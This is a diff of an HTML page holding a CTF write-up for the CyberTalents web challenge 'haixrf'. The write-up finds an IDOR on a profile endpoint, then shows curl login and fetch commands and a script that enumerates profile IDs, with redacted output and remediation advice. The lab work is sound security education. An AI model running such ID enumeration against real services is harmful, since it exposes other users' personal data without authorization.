@@ -4,14 +4,23 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#07090d">
-  <meta name="description" content="CTF challenge write-up by Hussain Mohamed (humo8dy), with technical notes and investigation details.">
-  <title>CTF Write-up — humo8dy</title>
+  <meta name="description" content="Inspect a web challenge&#x27;s profile and identifier handling, reproduce the relevant request flow, and document the validation weakness.">
+  <meta name="robots" content="index,follow">
+  <meta property="og:title" content="haixrf — CyberTalents / Web | humo8dy">
+  <meta property="og:description" content="Inspect a web challenge&#x27;s profile and identifier handling, reproduce the relevant request flow, and document the validation weakness.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://humo8dy.github.io/ctfs/cybertalents/web/haixrf/">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://humo8dy.github.io/ctfs/cybertalents/web/haixrf/">
+  <title>haixrf — CyberTalents / Web | humo8dy</title>
+  <link rel="icon" type="image/svg+xml" href="/assets/images/favicon.svg">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261220-readable-arch">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-toc-fix">
-  <script src="/assets/js/ctf-kb.js?v=20261229-toc-fix" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-haixrf">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -19,35 +28,141 @@
     <div class="kb-topbar-inner">
       <a class="kb-brand" href="/" aria-label="Hussain Mohamed home">HM<span>/</span>HUMO8DY</a>
       <nav class="kb-top-nav" aria-label="Write-up navigation">
-        <a class="kb-home-link" href="/">Home</a><a href="/experience/">Experience</a><a href="/projects/">Projects</a>
-        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a><a href="/contact/">Contact</a>
+        <a class="kb-home-link" href="/">Home</a>
+        <a href="/experience/">Experience</a>
+        <a href="/projects/">Projects</a>
+        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a>
+        <a href="/contact/">Contact</a>
         <a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">Source repository ↗</a>
       </nav>
     </div>
   </header>
   <main class="kb-shell" id="kb-main">
-    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb">
-      <a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span>
-    </nav>
+    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb"><a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span><span class="kb-crumb-sep">›</span><a href="/ctfs/?category=Web">Web</a><span class="kb-crumb-sep">›</span><span class="kb-breadcrumb-current">haixrf</span></nav>
     <section class="kb-writeup-top" aria-labelledby="kb-writeup-title">
-      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / CATEGORY</div>
-      <h1 id="kb-writeup-title">Loading write-up…</h1>
-      <p class="kb-writeup-summary" id="kb-writeup-summary">Loading the local Markdown source.</p>
-      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"></div>
+      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / WEB</div>
+      <h1 id="kb-writeup-title">haixrf</h1>
+      <p class="kb-writeup-summary" id="kb-writeup-summary">Inspect a web challenge&#x27;s profile and identifier handling, reproduce the relevant request flow, and document the validation weakness.</p>
+      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"><span class="kb-meta-item"><strong>PLATFORM</strong>CyberTalents</span><span class="kb-meta-item"><strong>CATEGORY</strong>Web</span><span class="kb-meta-item"><strong>DIFFICULTY</strong>Easy</span></div>
       <div class="kb-writeup-actions">
-        <a class="kb-raw-link" id="kb-raw-link" href="#" target="_blank" rel="noopener noreferrer">VIEW RAW MARKDOWN ON GITHUB</a>
-        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"></span><span id="kb-next"></span></div>
+        <a class="kb-raw-link" id="kb-raw-link" href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/haixrf/haixrf_writeup.md" target="_blank" rel="noopener noreferrer">VIEW SOURCE MARKDOWN ON GITHUB</a>
+        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"><a href="/ctfs/cybertalents/web/game-zone/">← Game Zone</a></span><span id="kb-next"></span></div>
       </div>
     </section>
     <section class="kb-article-layout" aria-label="Write-up contents">
-      <aside class="kb-toc"><h2>On this page / Contents</h2><nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><span>Generating table of contents…</span></nav></aside>
-      <article class="kb-article">
-        <div class="kb-markdown" id="kb-markdown"><div class="kb-loading">Loading the write-up…</div></div>
+      <aside class="kb-toc">
+        <h2>On this page / Contents</h2>
+        <nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><a href="#haixrf-web-security-challenge-writeup" data-target-id="haixrf-web-security-challenge-writeup" data-level="2">haixrf — Web Security Challenge Writeup</a><a href="#1-challenge-overview" data-target-id="1-challenge-overview" data-level="2">1. Challenge Overview</a><a href="#2-initial-reconnaissance" data-target-id="2-initial-reconnaissance" data-level="2">2. Initial Reconnaissance</a><div class="kb-toc-children"><a href="#step-1-exploring-the-web-application" data-target-id="step-1-exploring-the-web-application" data-level="3">Step 1: Exploring the Web Application</a><a href="#step-2-inspecting-the-session-and-url-structure" data-target-id="step-2-inspecting-the-session-and-url-structure" data-level="3">Step 2: Inspecting the Session and URL Structure</a></div><a href="#3-testing-and-automation" data-target-id="3-testing-and-automation" data-level="2">3. Testing and Automation</a><div class="kb-toc-children"><a href="#step-3-checking-authentication-and-http-methods-with-curl" data-target-id="step-3-checking-authentication-and-http-methods-with-curl" data-level="3">Step 3: Checking Authentication and HTTP Methods with curl</a><div class="kb-toc-children"><a href="#observed-output-sanitized" data-target-id="observed-output-sanitized" data-level="4">Observed Output (Sanitized)</a><a href="#what-i-learned-from-this-output" data-target-id="what-i-learned-from-this-output" data-level="4">What I Learned from This Output</a></div><a href="#step-4-enumerating-profile-ids" data-target-id="step-4-enumerating-profile-ids" data-level="3">Step 4: Enumerating Profile IDs</a><div class="kb-toc-children"><a href="#sample-output-redacted" data-target-id="sample-output-redacted" data-level="4">Sample Output (Redacted)</a></div></div><a href="#4-vulnerability-analysis" data-target-id="4-vulnerability-analysis" data-level="2">4. Vulnerability Analysis</a><a href="#5-how-to-fix-it" data-target-id="5-how-to-fix-it" data-level="2">5. How to Fix It</a></nav>
+      </aside>
+      <article class="kb-article" aria-labelledby="kb-writeup-title">
+        <div class="kb-markdown" id="kb-markdown"><h2 id="haixrf-web-security-challenge-writeup">haixrf — Web Security Challenge Writeup</h2>
+<ul>
+<li><strong>Platform:</strong> CyberTalents</li>
+<li><strong>Category:</strong> Web Security</li>
+<li><strong>Difficulty:</strong> Easy</li>
+</ul>
+<hr>
+<h2 id="1-challenge-overview">1. Challenge Overview</h2>
+<p>When I opened the <code>haixrf</code> challenge, the description mentioned: <em>"We are haixrf done? Not get me."</em></p>
+<p>At first glance, the name <code>haixrf</code> looks like a play on <strong>CSRF</strong> (Cross-Site Request Forgery), and the note about an unfinished site with "Not get me" nudges me to pay attention to HTTP methods, endpoints, and how the application handles user identifiers and requests.</p>
+<hr>
+<h2 id="2-initial-reconnaissance">2. Initial Reconnaissance</h2>
+<h3 id="step-1-exploring-the-web-application">Step 1: Exploring the Web Application</h3>
+<p>I started by visiting the challenge URL in my browser:
+1. I registered a new account and logged in.
+2. Once authenticated, the navigation bar showed a <strong>Profile</strong> link, which took me to a profile page at <code>/profile/&lt;id&gt;</code> (for example, <code>/profile/1b</code>).
+3. Inside the profile page, I saw fields for <strong>Name</strong> and <strong>Email</strong>, along with an <strong>Edit Profile</strong> button.
+4. Clicking <strong>Edit Profile</strong> did not trigger any visible action or request in the browser's <strong>Network</strong> tab, which matched the idea of an unfinished front-end feature.</p>
+<h3 id="step-2-inspecting-the-session-and-url-structure">Step 2: Inspecting the Session and URL Structure</h3>
+<p>Looking closely at the URL <code>/profile/1b</code>, I noticed two interesting details:
+- The identifier <code>1b</code> is in <strong>hexadecimal</strong> (<code>0x1b</code> equals <code>27</code> in decimal).
+- When I changed the path manually to <code>/profile/1</code>, the server returned a different profile (<code>user_1</code>) instead of blocking me or returning my own profile.</p>
+<p>This immediately pointed toward an <strong>Insecure Direct Object Reference (IDOR)</strong> vulnerability on the <code>/profile/&lt;id&gt;</code> endpoint: the server fetches profile data using the <code>&lt;id&gt;</code> supplied in the URL without verifying whether the logged-in user is authorized to view that specific profile.</p>
+<hr>
+<h2 id="3-testing-and-automation">3. Testing and Automation</h2>
+<h3 id="step-3-checking-authentication-and-http-methods-with-curl">Step 3: Checking Authentication and HTTP Methods with <code>curl</code></h3>
+<p>Before running an automated loop, I tested logging in via <code>POST</code> and fetching <code>/profile/1</code> from the terminal to verify how cookies and redirects behaved:</p>
+<div class="language-bash highlight">
+<span></span><code><span class="nv">base</span><span class="o">=</span><span class="s2">"http://&lt;target-instance&gt;.web.cybertalentslabs.com"</span>
+curl<span class="w"> </span>-i<span class="w"> </span>-s<span class="w"> </span>-c<span class="w"> </span>/tmp/c.txt<span class="w"> </span>-L<span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span>-d<span class="w"> </span><span class="s2">"email=test@test.com&amp;password=1234"</span><span class="w"> </span><span class="s2">"</span><span class="nv">$base</span><span class="s2">/login"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>head<span class="w"> </span>-n<span class="w"> </span><span class="m">25</span>
+curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>/tmp/c.txt<span class="w"> </span>-L<span class="w"> </span><span class="s2">"</span><span class="nv">$base</span><span class="s2">/profile/1"</span>
+rm<span class="w"> </span>-f<span class="w"> </span>/tmp/c.txt
+</code></div>
+<h4 id="observed-output-sanitized">Observed Output (Sanitized)</h4>
+<div class="language-text highlight">
+<span></span><code>HTTP/1.1 302 FOUND
+Server: nginx/1.27.1
+Content-Type: text/html; charset=utf-8
+Location: /
+Set-Cookie: session=&lt;session_cookie&gt;; HttpOnly; Path=/
+
+HTTP/1.1 405 METHOD NOT ALLOWED
+Server: nginx/1.27.1
+Allow: GET, HEAD, OPTIONS
+</code></div>
+<p>Followed by the HTML of <code>/profile/1</code> showing:
+</p><div class="language-html highlight">
+<span></span><code><span class="p">&lt;</span><span class="nt">p</span> <span class="na">id</span><span class="o">=</span><span class="s">"profile-name"</span><span class="p">&gt;</span>user_1<span class="p">&lt;/</span><span class="nt">p</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">p</span> <span class="na">id</span><span class="o">=</span><span class="s">"profile-email"</span><span class="p">&gt;&lt;</span><span class="nt">redacted</span><span class="p">&gt;</span>@examble.com<span class="p">&lt;/</span><span class="nt">redacted</span><span class="p">&gt;&lt;/</span><span class="nt">p</span><span class="p">&gt;</span>
+</code></div><p></p>
+<h4 id="what-i-learned-from-this-output">What I Learned from This Output</h4>
+<ol>
+<li>The <code>POST</code> request to <code>/login</code> succeeded and issued a <code>session</code> cookie (<code>302 FOUND</code> redirecting to <code>/</code>).</li>
+<li>Passing <code>-L</code> caused <code>curl</code> to follow the <code>302</code> redirect to <code>/</code> using <code>POST</code>, which returned <code>405 Method Not Allowed</code> because <code>/</code> expects <code>GET</code>. Separating the login request (without <code>-L</code>) from subsequent <code>GET</code> requests avoids noisy <code>405</code> responses.</li>
+<li>Viewing <code>/profile/1</code> while authenticated as another user confirmed missing authorization checks on <code>/profile/&lt;id&gt;</code>.</li>
+</ol>
+<h3 id="step-4-enumerating-profile-ids">Step 4: Enumerating Profile IDs</h3>
+<p>Instead of testing IDs one by one by hand, I wrote a small shell script (<code>enumerate_profiles.sh</code>) to authenticate, save the session cookie, and query a set of candidate IDs (both decimal and hexadecimal values) while extracting the <code>profile-name</code> and <code>profile-email</code> elements.</p>
+<p>You can find the script in <a href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/haixrf/enumerate_profiles.sh" target="_blank" rel="noopener noreferrer"><code>enumerate_profiles.sh</code></a>.</p>
+<div class="language-bash highlight">
+<span></span><code>chmod<span class="w"> </span>+x<span class="w"> </span>enumerate_profiles.sh
+./enumerate_profiles.sh<span class="w"> </span><span class="s2">"http://&lt;target-instance&gt;.web.cybertalentslabs.com"</span><span class="w"> </span><span class="s2">"test@test.com"</span><span class="w"> </span><span class="s2">"1234"</span>
+</code></div>
+<h4 id="sample-output-redacted">Sample Output (Redacted)</h4>
+<div class="language-text highlight">
+<span></span><code>=== ID: 0 ===
+        &lt;p id="profile-name"&gt;user_0&lt;/p&gt;
+--
+        &lt;p id="profile-email"&gt;&lt;redacted&gt;@examble.com&lt;/redacted&gt;&lt;/p&gt;
+=== ID: 1 ===
+        &lt;p id="profile-name"&gt;user_1&lt;/p&gt;
+--
+        &lt;p id="profile-email"&gt;&lt;redacted&gt;@examble.com&lt;/redacted&gt;&lt;/p&gt;
+...
+=== ID: 3 ===
+        &lt;p id="profile-name"&gt;flag{REDACTED}&lt;/p&gt;
+--
+        &lt;p id="profile-email"&gt;&lt;redacted&gt;@examble.com&lt;/redacted&gt;&lt;/p&gt;
+...
+=== ID: 1a ===
+        &lt;p id="profile-name"&gt;user_26&lt;/p&gt;
+--
+        &lt;p id="profile-email"&gt;&lt;redacted&gt;@examble.com&lt;/redacted&gt;&lt;/p&gt;
+=== ID: 1b ===
+        &lt;p id="profile-name"&gt;test&lt;/p&gt;
+--
+        &lt;p id="profile-email"&gt;test@test.com&lt;/p&gt;
+</code></div>
+<hr>
+<h2 id="4-vulnerability-analysis">4. Vulnerability Analysis</h2>
+<ul>
+<li><strong>Root Cause:</strong> <strong>IDOR (Broken Object Level Authorization)</strong> in the <code>/profile/&lt;id&gt;</code> route. The backend looks up and renders profile records by <code>&lt;id&gt;</code> directly from the URL path without checking ownership or access permissions against the authenticated user's session.</li>
+<li><strong>Interesting Details:</strong></li>
+<li>IDs <code>0</code>, <code>1</code>, <code>2</code>, <code>3</code>, <code>4</code>, <code>5</code> followed sequential numbering, while <code>1a</code> (<code>26</code> in decimal) mapped to <code>user_26</code> and <code>1b</code> (<code>27</code> in decimal) was my newly registered account.</li>
+<li>Inspecting a specific low-numbered profile (<code>ID: 3</code>) exposed sensitive challenge data stored inside the <code>profile-name</code> field.</li>
+</ul>
+<hr>
+<h2 id="5-how-to-fix-it">5. How to Fix It</h2>
+<ol>
+<li><strong>Enforce Authorization Checks:</strong> On <code>/profile/&lt;id&gt;</code>, compare the requested profile owner against the authenticated user's identity (and verify role/admin privileges when appropriate), returning <code>403 Forbidden</code> if unauthorized.</li>
+<li><strong>Avoid Predictable Sequential IDs Where Appropriate:</strong> Use non-guessable identifiers (such as UUIDs) alongside strict server-side access control—never rely on obscurity alone.</li>
+<li><strong>Use Proper HTTP Methods:</strong> Ensure login and state-changing actions only accept their intended HTTP methods and handle redirects cleanly.</li>
+</ol></div>
         <div class="kb-article-end"><a href="/ctfs/">← BACK TO CTF EXPLORER</a><a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">SOURCE REPOSITORY ↗</a></div>
       </article>
     </section>
   </main>
-  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>CHALLENGE NOTES · TECHNICAL EVIDENCE · REDACTED FLAGS</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
+  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>DOCUMENT THE PROCESS · UNDERSTAND THE WEAKNESS · LEARN THE DEFENSE</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
   <div class="kb-toast" id="kb-toast" role="status" aria-live="polite"></div>
 </body>
 </html>
